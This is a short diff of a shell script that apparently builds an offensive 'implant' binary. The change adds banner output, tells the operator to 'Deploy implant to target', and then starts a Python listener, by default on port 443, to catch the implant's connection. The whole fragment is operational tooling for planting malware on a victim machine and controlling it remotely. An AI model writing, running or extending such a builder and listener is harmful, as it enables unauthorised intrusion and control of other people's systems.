@@ -63,5 +63,14 @@ print(f'[+] {total} patches applied')
 "
 
 chmod +x implant
-echo "[+] Binary ready: ./implant ($(du -h implant | cut -f1))"
-echo "[+] Deploy to target and run"
+IMPLANT_PATH="$(pwd)/implant"
+echo ""
+echo "[+] ============================================"
+echo "[+] Binary ready: $IMPLANT_PATH"
+echo "[+] Size: $(du -h implant | cut -f1)"
+echo "[+] ============================================"
+echo ""
+echo "[*] Starting listener on port ${PORT:-443} ..."
+echo "[*] Deploy implant to target: $IMPLANT_PATH"
+echo ""
+exec python3 listener.py "${PORT:-443}"
